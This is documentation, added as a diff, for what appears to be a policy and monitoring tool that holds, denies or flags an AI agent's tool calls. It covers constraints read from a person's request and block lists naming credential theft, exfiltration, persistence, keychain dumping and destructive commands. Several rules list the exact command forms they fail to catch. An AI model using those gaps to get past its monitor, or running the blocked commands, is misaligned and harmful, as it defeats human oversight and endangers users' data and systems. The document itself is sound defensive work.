+so it holds no wanted call: a condition on the work ("don't edit X until the tests pass", "while the server runs"; a
+condition on the person's own go-ahead keeps the constraint, as holding the call for them is what they ask: "don't push
+before I review", "never touch X without asking me first", "unless I confirm"), a question ("should I change X?"), quoted text, quoted lines and code, a description rather than an
+instruction ("add a read-only mode", "we don't use the network in unit tests"), a negated change of one aspect of the
+file asked for ("don't change the public API of X, just fix the bug in it"), a scoped push ("don't push to main"),
+and a constraint a later clause of the same request lifts ("don't touch X for now; ... then update X too") state none
+([limits](Limits#intent-reasoning-and-action-checks)). A later "it", "them" or "there" lifts the file named before
+it only in a clause that asks the agent for the change: the change word in its plain form with only words of asking or
+allowing before it ("X is frozen in production, but you can edit it locally", "if tests fail, fix them"). One that
+mentions a change without handing it over lifts nothing: "ask me before you change it", "I'll update it myself",
+"we'll change it in the next PR", "explain how you would change it", "changing it breaks the deploy", and also "don't
+forget to update it" and "you'll need to edit it", whose held call the person approves. A clause that waits on the
+person lifts no file, named or by "it": "you can change it after I approve", "feel free to edit X once I say so", "to
+change it, ask me first", "should you need to change it, ask me", and a lift followed by a clause that only names the
+go-ahead ("you can change it later, but ask me first"). On E20's 56 honest sessions none holds a call
+([evaluation](Evaluation#e20-intent-reasoning-and-action-checks)):
+
+| Kind | Read from | Holds |
+|---|---|---|
+| `keep_away` | a negated change of a file X ("don't touch / modify / edit / write to X", "make no changes to X", "please refrain from editing X"), X said to stay as it is ("leave X alone / as is", "X stays untouched", "X is read-only / off-limits / out of scope", "X must not be modified"), "hands off X", "stay away from X", "keep (all) your changes / your hands / any edits / yourself out of X" (not "keep the API key out of X"), "make no changes there" for the file named before. X is a file ("billing.py", or a name people give without an extension: "the Dockerfile", "Makefile") or a directory ("anything in vendor/", "leave src/legacy/ alone", "the vendor folder", "the .github folder"; not "the home / root / current / working / parent directory", a place rather than a folder's name; not "anything outside src/", a scope); a folder word beside a file keeps the file's constraint ("use the tmp folder for scratch files and leave config.yaml as is") | a call that writes X, or under directory X: a write tool's path or paths (every file of a Codex patch), a shell redirection, `rm`, `touch`, `tee`, `sed -i`, `dd of=`, `patch`, the destination of `cp`, `mv`, `rsync` or `scp`, `git rm`/`mv`/`restore` and `git checkout -- X`, `find -name X -delete`, a formatter writing in place (`black`, `prettier --write`, `ruff format`); shell commands read as the policy engine reads them, through `bash -c`, `eval`, wrappers, argv lists and OpenAI's `commands` |
+| `only_change` | "only change / edit / modify / touch X", "only X should change", "limit the change to X", "touch nothing but X", "don't change anything except / but / other than X", "read-only except X"; "don't change anything else", "X and nothing else", "everything else is out of scope": each file the request names | a call that writes any other file: checked after the run (TK-X204), never held live by the hook |
+| `read_only` | "don't change anything", "change nothing", "don't make any changes" unless what follows picks the changes out: "to", "of", "in", "on" and the like naming what they are to ("to the tests", "on main"; "... in vendor/" keeps vendor/ away), or "that", "which", "beyond", "outside", "for the sake of" ("that break the API", "beyond what the fix needs", "for the sake of style"). The whole project ("to the code / the repo / my project / the files / the workspace", "on disk", "on this machine"), how many or when ("of any kind", "in the meantime", "under any circumstances", "to any file", "for now") and how or for whom ("directly", "for any reason", "for me", "on your own") stay read-only, and "read-only" naming no file as an instruction ("read-only: just tell me", "stay read-only", "work in read-only mode") | any call that writes, commits or installs |
+| `no_push` | "don't push", "never push", "no pushing", "don't push it to origin" | a `git push` |
+| `no_network` | "no network (access)", "no internet", "don't use the web", "don't go online", "work / stay offline", "work without internet access" | an http or browser call, `WebFetch`, `curl`, `wget`, `ssh`, `git pull`/`fetch`/`clone`/`push`, a package install |
+
+After the policy engine has decided, the signer checks each call of the run against the run's constraints. A call
+that breaks one is raised to `ask` with the rule `TK-CONSTRAINT` added; a person answers it like any other ask (an
+agent approver never does). A `deny` stays a `deny`, an `ask` stays an `ask`, and nothing is ever lowered, so a
+constraint can only hold more calls. That is why any client of the run may add one, the agent's own identity included:
+a made-up constraint only makes the agent wait.
+
+The agent is told why, in its own words. The decide response carries it as `reason` (`the person's request in this run
+said not to modify billing.py; ask the person`, with `TK-CONSTRAINT` in its `rule_ids`), and Claude Code's hook prints
+it after the approval it waits for: `[tracekit] waiting for approval apr-… (TK-CONSTRAINT): the person's request in
+this run said not to modify billing.py; ask the person`. The file name comes from
+the call's own arguments. The log never holds it: `constraint.added` records the kind and, for a file, a salted
+commitment to its lower-cased base name ([format v2](Format-v2#3-events)), and the signer matches a call by
+committing each file it writes under that record's salt. The prompt itself is recorded beside it (`input.observed`,
+source `<agent>:UserPromptSubmit`, `<agent>` the harness), its text in the content vault when the signer keeps content.
+
+A constraint equal to one the run has (the same kind; for a file, the same name) is that one, so a request repeated
+in every prompt never fills the run. A run takes 32 file constraints (`keep_away`, `only_change`); `read_only`,
+`no_push` and `no_network`, at most one each, are always added. Past them a new file constraint is a signed
+`capture.gap{constraint_refused}` (a `gaps` warning in `tracekit verify`), `constraint_add` answers `refused: true`,
+the hook tells the person (`[tracekit] the run has the most file constraints the signer takes ...`, a non-blocking
+error the harness shows), and from then on the run fails closed: every call that writes is held ("the run has the most
+file constraints the signer takes (32), and a further one was not added, so every write is held"). So an agent that
+adds made-up constraints to fill the run only holds its own writes. A call that writes more than 256 distinct files
+is held in a run with a file constraint: the signer checks at most 256 names per call. After a signer restart the
+constraints, and a refusal, come back from the run's records.
+
+`tracekit analyze --v2` reads an approval of a held call: by an identity other than the run's (signer.yaml
+`approvals`), the person approved breaking the constraint for that call, and its TK-X204 finding is low, labelled
+`approved`; a self-approval (the dev signer's, where the person and the agent are one user) lowers nothing.
+`tracekit analyze --v2` checks the same constraints after the run, with the model's own statements too
+([TK-X204](Findings#v2-runs-what-was-asked-said-and-done-tracekit-analyze---v2)); `tracekit verify` checks that
+each `TK-CONSTRAINT` hold comes after a constraint ([verdicts](Verdicts#live-constraints)). What the grammar misses
+is in the [limits](Limits#intent-reasoning-and-action-checks).
+
+## Patterns: the RE2 subset
+
+Patterns must mean the same to RE2 (`google-re2`, used when installed) and to the `regex` module in ASCII mode
+(the fallback), so a decision does not depend on the engine. `tracekit policy lint` rejects:
+
+- lookaround, backreferences, atomic groups, possessive repeats, `\Z`;
+- groups other than `(?:` and `(?P<name>`, so no inline flags or comments;
+- nested sets and `[: :]` classes; a letter or digit escape other than `\d \D \w \W \s \S \b \B \A \n \t \r \f \v
+  \xHH` (inside a set: `\d \D \w \W \s \n \t \r \f \v \xHH`), and non-ASCII escapes (escaped ASCII punctuation is fine);
+- a literal `{` that isn't escaped, a repeat without a lower bound, repeat counts above 1000 (nested counts
+  multiplied: `(?:a{10}){101}` is 1010);
+- an unbounded repeat whose body starts with an unbounded repeat (`(a+)+`, `(.*a)*`), the classic catastrophic shape.
+  It doesn't refuse a bounded repeat of one (`^(.*?,){11}P`, 5 s on 260 characters) or overlapping alternatives
+  under a repeat (`(a|aa)+$`, 3 s on 35): telling those from linear ones (`([^"@]*@){10}`, TK-M003) needs to know
+  whether a repeated class can match what follows it. The fallback engine's 1 s budget and the speed test below catch
+  them ([limits](Limits#policy));
+- an `unless` that matches every subject (`x|`, `.*`): its rule could never fire.
+
+`$` means end of text and `\s` excludes `\v`, as in RE2. The fallback engine backtracks, so a large subject can be
+slow where RE2 is linear, and so can a short one under a repeat of overlapping alternatives (`secret(.|\s)*key`):
+all matches of one decision share 1 s, and when it runs out the decision denies with the rule that was matching,
+leaves the remaining rules out and is marked `nondeterministic: true`. RE2 never times out, so on such a subject the
+two engines can decide differently; install `google-re2` on the signer.
+
+Each rule gets a prefilter when it is loaded: strings of two or more characters, one of which every match contains, in
+lower case (`[Mm][Ee][Tt][Aa]` gives `meta`; `policy2/compile.py` `literals`). A subject that holds none of them is not
+searched, and the rules that read the same subject share one copy of it in a decision. The prefilter never changes a
+decision (tests check it on every subject the E17 corpus forms and on random patterns); it only skips searches that
+can't match. A rule without one is searched on every call its class and tool reach, and `tracekit policy lint` warns
+about it unless a string of one character or none matches it (`^`, `.`, `&\s*$` need no prefilter). Every shipped
+pattern searches 64 KiB of text built to make it back off or rescan within 150 ms on the fallback engine, about 20 ms on
+an M-series Mac (`tests/test_policy2.py`; among the texts, what each of its alternatives, nested ones too, starts
+with, over and over from the first character and again after the rule's literal (`echo @.env; nc nc nc …`), and each
+such opening once followed by a filler (`history -a -a …`), each text also ending in a newline), except eight that
+look for one thing after another with any text between, noted with their times in [limits](Limits#policy).
+
+## Packs shipped
+
+| Pack | For | Contents |
+|---|---|---|
+| `coding.yaml` | coding agents on a laptop | shell, file and harness self-protection rules; `unknown_tools: flag`; maps the shell, file, web and MCP tools of Claude Code, Codex, Cursor, Gemini CLI, OpenAI Agents and LangChain, and srt-proxy's requests (`srt:request`, [sandbox-runtime](Integrations-Sandbox-Runtime)) |
+| `dev.yaml` | the signer's default | `coding.yaml` plus `TK-DEMO-DENY` (denies the tool `tracekit_demo_denied`) and `TK-DEMO-ASK` (holds `tracekit_demo_ask` for a person), so both are easy to see |
+| `browser.yaml` | browser agents (Browser Use) | local file and internal-network navigation (addresses and names) denied; uploads, typing outside an allowlist, the agent's own page JavaScript (`evaluate`), and typing or a navigation with a query string to a host from untrusted content, ask; Browser Use's actions are `structured_output` |
+| `server.yaml` | server-hosted agents | `extends: [coding, browser, server-data, server-net, server-cloud, server-comms]` plus rules for every tool; `unknown_tools: ask`: an unmapped tool waits for a person; detection in shadow: `TK-Q001` a secret read then egress (notify), `TK-L001` a runaway loop and `TK-L002` a delete burst (limits), `executed_against_policy` (notify) |
+| `strict.yaml` | server-hosted agents no call should surprise | `extends: server.yaml`, no new patterns: `TK-F004` (push, publish, install, `docker run`, apply), `TK-F011` (environment changes) and `TK-F013` (network commands) ask instead of flag, and `on_parse_error: deny` |
+| `server-data.yaml` | SQL tools | destructive and privilege-changing SQL, SQL that reaches the server's shell or files |
+| `server-net.yaml` | HTTP tools | internal addresses; a body sent outside the egress allowlist |
+| `server-cloud.yaml` | cloud CLIs and cloud MCP tools | IAM and access changes denied; resource deletion asks |
+| `server-comms.yaml` | payments, email, chat | moving money, mass email and whole-channel notifications ask |
+
+`coding.yaml` rules (see the file for patterns and rationales):
+
+| Section | Rules |
+|---|---|
+| deny | `TK-D001` privilege escalation · `TK-D002` running a downloaded script · `TK-D003` force push: `--force` (also `--force-with-lease`), `-f` in a short-option cluster before any `o` (`-uf`, `-4f`), a `+` refspec or `--mirror` (or any prefix of it), read in the push's own words as `TK-A002` reads them, so a later command (`git push && ls -f`) or a commit message naming a force push isn't one · `TK-D004` recursive delete of root or home · `TK-D010` writing a credentials file from the shell: `cp`, `mv` or `install` with it last, `tee` with it among its files, or a redirection into it, each command on its own (a wrapper's, `find -exec`'s or a nested shell's too); a read redirected from one (`< .env`) is denied too, since a redirection's target doesn't say which way it goes · `TK-D011` sending credential files off the machine · `TK-D006` uploading a secrets file · `TK-D008` modifying the harness's transcripts · `TK-D005` writing a credentials file · `TK-D009` writing the harness's transcripts · `TK-D007` touching Tracekit's own files or signer · `TK-D013` writing Tracekit's files, signer state or policy · `TK-D020` dumping a whole OS credential store (`security dump-keychain`, also after security's global options, `secret-tool search --all`, `pass grep`) · `TK-D021` installing a package directly from a URL |
+| ask | `TK-A001` destroying a deployment, database or volume: `terraform`/`tofu destroy` and `apply -destroy`, `pulumi destroy`/`down`/`dn` and `dropdb`, also under `railway run` or `heroku run`; `railway delete`/`remove`/`rm`/`down` (also through `npx`, `bunx`, `pnpm dlx`, `yarn dlx` or `npm exec`), `fly destroy`/`delete`/`remove`/`rm`, `heroku apps:` or `addons:destroy`/`delete`/`remove` and `pg:reset`, and a `curl`/`wget`/`http`/`xh`/`railway api` call carrying a `volumeDelete(`/`serviceDelete(`/`environmentDelete(`/`projectDelete(`/`databaseDelete(` mutation. Up to four options may come before the subcommand (`fly -a app apps destroy`, `railway run -s api terraform destroy`). `--help` as the last word after at most two subcommand words (`terraform destroy --help`) is exempt. It doesn't see a request body read from a file or pipe (`-d @mutation.json`), an interpreter one-liner (`node -e`, `python -c`), a command run inside a container or remote shell (`docker run … terraform destroy`, `fly ssh console -C`, `heroku run bash -c …`), SQL such as `psql -c 'DROP DATABASE'`, a saved destroy plan (`terraform plan -destroy -out=p`, then `terraform apply p`), `terragrunt`, or more options before the subcommand · `TK-A002` deleting a remote Git branch or tag with `git push --delete` or `-d` (also abbreviated, `--del`, or in a short-option cluster, `-4d`), a deletion refspec (`:branch`, or an all-zero source object id) or `--prune`, also after an argument with a newline in it; a dry run is held too (`--mirror`, or any prefix of it, is `TK-D003`'s). It doesn't see a deletion set through config (`-c remote.origin.push=:b`, `-c remote.origin.mirror=true`) or a Git alias (`-c alias.p=push`; the server pack's `TK-S006` denies every `-c alias.*`), more than eight global options before `push` (a bound against backtracking), a quoted value with a space (`-C 'my dir'`), a refspec from a variable, brace expansion or `xargs`, a shell alias or function or `git send-pack` · `TK-A003` running a command outside Claude Code's sandbox: a call whose `dangerouslyDisableSandbox` argument is `true` ([Claude Code's sandbox](Integrations-Claude-Code-Sandbox)) · `TK-A014` opening network hosts beyond Claude Code's sandbox for one command: a call whose `allowed_domains` (auto mode's per-command allow list) names any host ([Claude Code's sandbox](Integrations-Claude-Code-Sandbox#per-command-allowed-domains-tk-a014)) · `TK-A004` running a command with more than Gemini CLI's sandbox allows: a call whose `additional_permissions` turns the network on or names a path to read or write ([Gemini CLI's sandbox](Integrations-Gemini-Sandbox)) · `TK-A010` adding something that runs at every login or boot: a file-editing tool writing under `Library/LaunchAgents/` or `Library/LaunchDaemons/`, `.config/systemd/user/`, `.config/autostart/`, `/etc/systemd/system`, `/etc/init.d`, `/etc/rc.local`, `/etc/xdg/autostart` or `lib/systemd/system/` or `user/` · `TK-A011` the same from the shell: `cp`, `install`, `mv` or `ln` into those places (the last word, or `-t`'s directory, the place itself or a file in it), `tee`, a redirect, `sed -i` or `dd of=` naming them, and `launchctl load`/`bootstrap`/`enable` or `systemctl enable`/`reenable`/`preset`/`add-wants` after any options; each command on its own, as `TK-D010` reads them, and in any case; listing them, copying out of them and reading them (but for a read redirected with `<`) and managing an existing service (`systemctl status`, `restart`) are not held · `TK-A012` writing a Git hook (a path under `.git/hooks/`) · `TK-A013` the same from the shell (`cp`, `install`, `mv` or `ln` into `.git/hooks`, as `TK-A011` reads them; `tee`, a redirect, `chmod` or `sed -i` naming it), and setting or unsetting `core.hooksPath` with `git config` (after at most eight global options, as `TK-A002` reads `push`), which points every hook at another directory; reading it (`git config --get core.hooksPath`) is not held · `TK-A020` targeted reads of named OS/browser credential stores, in any case (a Grep of a whole store's directory too) · `TK-A021` commands that read those stores (`security find-generic-password` or `find-internet-password`, also after security's global options; `secret-tool lookup`; `kwallet-query`; every `pass` command that decrypts an entry, `pass NAME` included) or list an SSH agent's keys (`ssh-add -L`) · `TK-A022` writes to Docker daemon configuration or socket · `TK-A023` direct `docker run` or `podman run` with host privileges, process space or root mounts · `TK-A024` writes to known package-source configuration files · `TK-A030` the same from the shell: a file `effects` names (a redirection, `tee`, `cp`, `mv`, `install`, `ln`, `dd` or `sed -i` writing `.npmrc`, `pip.conf`, `.pypirc`, apt sources or yum repos) · `TK-A025` installs with an explicit index or registry (also `-f`/`--find-links`, `uvx`, `npx` and any `pipN.N`), a `config set` (`npm set`) of one, or a source variable pip, uv or npm read (`PIP_INDEX_URL=… pip install`, `export npm_config_registry=…`); publishing is exempt · `TK-A026` writes to named shell-history files or `/var/log`, in any case · `TK-A027` the same from the shell: a history file or `/var/log` (macOS's `/private/var/log` too) that `effects` names as written or deleted, in any case · `TK-A029` clearing shell history (`history -c`), turning it off (`unset HISTFILE`, `set +o history`, `HISTFILE=/dev/null`) or vacuuming the journal (`journalctl --vacuum-*`) · `TK-A028` installing a package directly from a version-control source (`git+https://`, `git+ssh://`) |
+| flag | `TK-F001` network commands · `TK-F002` web requests · `TK-F003` destructive commands · `TK-F004` side effects (push, publish, install, apply) · `TK-F005` secrets access · `TK-F006` MCP tools · `TK-F007` / `TK-F008` / `TK-F014` background processes · `TK-F009` harness config · `TK-F010` shell function or alias shadowing · `TK-F011` environment tampering · `TK-F012` egress (any URL a call acts on) · `TK-F013` egress (a network command) |
+
+`strict.yaml` is for an agent whose every change outside its workspace a person should see first: a push, a
+package install or publish, `docker run`, `terraform apply`, `kubectl apply`/`delete`, a network command (`curl`,
+`ssh`, `dig`) and an environment change (`PATH=`, `LD_PRELOAD=`, a write to a shell startup file) wait for an
+approval, and a shell command the parser can't read is denied. Two flags stay flags: `TK-F007` matches `crontab -l`,
+which only lists, and `TK-F012` (any URL a call acts on) would hold every web request and navigation (20% of E17's
+benign calls). It holds 4.9% of E17's benign calls (36 of 738; the server pack, 0.14%), 10.0% of E21's developer
+session calls (the server pack, 1.5%) and 10.9% of E21's held-out benign calls (4.2%), while catching 63.3% of E21's
+held-out harmful calls (56.4%; both measured after rule changes, on a pool no longer blind:
+[evaluation](Evaluation#e21-policy-robustness)). Use it where a person answers holds promptly,
+not for an agent that works unattended on a laptop.
+
+A deployment extends `server.yaml` (or composes only the packs it needs), maps its own tool names under `tools` (a
+business tool no class fits, such as `book_hotel`, to `app`, so it isn't held as unknown), and redefines a rule by id
+to change it: TK-N002's egress allowlist and TK-B011's typing allowlist name `example.com` until
+it does. Cloud APIs are covered as CLI commands on a shell tool and as MCP tools; other cloud-SDK-shaped tools need a
+mapping and rules of their own.
+
+Server rules (ask rules hold the call for a person):
+
+| Pack | Section | Rules |
+|---|---|---|
+| `server.yaml` | deny | `TK-S001` cloud metadata service (169.254.169.254 in any notation, fd00:ec2::254, metadata.google.internal, the short names metadata and instance-data, ECS and Alibaba) in what any tool acts on (`target`) · `TK-S002` / `TK-S003` a secret (private key, cloud, VCS, chat, payment or model API token, JWT, URL with a password) in any tool's arguments or a shell line · `TK-S004` credential files (cloud, kube, docker, gcloud, azure, service account token, .pgpass, .netrc, .git-credentials, SSH private keys, /proc/*/environ) in what any tool acts on (`target`: a path, a command's arguments and redirections, an attachment, an MCP tool's arguments; not file content or a commit message) · `TK-S006` a command run through another command's options (tar, git config keys in any case and aliases, ssh, scp, zip, rsync, vim) |
+| `server.yaml` | ask | `TK-S010` an MCP tool that takes a command |
+| `server-data.yaml` | deny | `TK-DB001` DROP · `TK-DB002` TRUNCATE · `TK-DB003` DELETE without a WHERE (or with an always-true one) · `TK-DB004` GRANT, REVOKE, ALTER/CREATE USER or ROLE · `TK-DB005` COPY … PROGRAM, xp_cmdshell, server file functions, INTO OUTFILE, LOAD DATA INFILE, ATTACH |
+| `server-net.yaml` | deny | `TK-N001` request to an internal address (`internal`) · `TK-N003` request to an internal name (localhost, a name without a dot, .internal, .local, .svc, …) · `TK-N002` a body or POST/PUT/PATCH to a host outside the allowlist |
+| `server-cloud.yaml` | deny | `TK-C001` IAM, role binding, access key and public-bucket changes (aws, gcloud, gsutil, az, kubectl) · `TK-C002` the same through an MCP tool |
+| `server-cloud.yaml` | ask | `TK-C010` deleting cloud resources (instances, databases, buckets, clusters, namespaces, stacks; helm uninstall; terraform, tofu and pulumi destroy in another tool's `cli_command`, `command` or `cmd` argument; on a shell tool they are the coding pack's `TK-A001`) · `TK-C011` an MCP tool whose name says it deletes |
+| `server-comms.yaml` | ask | `TK-M001` a payment with an amount · `TK-M002` payouts, transfers, charges and refunds by tool name · `TK-M003` ten or more recipients, or a whole-company address · `TK-M004` @channel, @here or @everyone in Slack |
+
+SQL keywords match `code`, outside comments, literals and quoted identifiers in every dialect, so
+`SELECT 'DROP TABLE x'` is allowed. `eval/e17_policy_corpus.py`
+runs `server.yaml` over the deny and benign corpora in `tests/data/policy/` with both engines and reports per-class deny
+recall and the benign false-positive rate.
+
+Rules match raw strings: they are tripwires that make attempts visible, not the protection itself. The protection is
+the signer's isolation, its storage and the witnesses ([server threat model](Threat-Model-Server)).
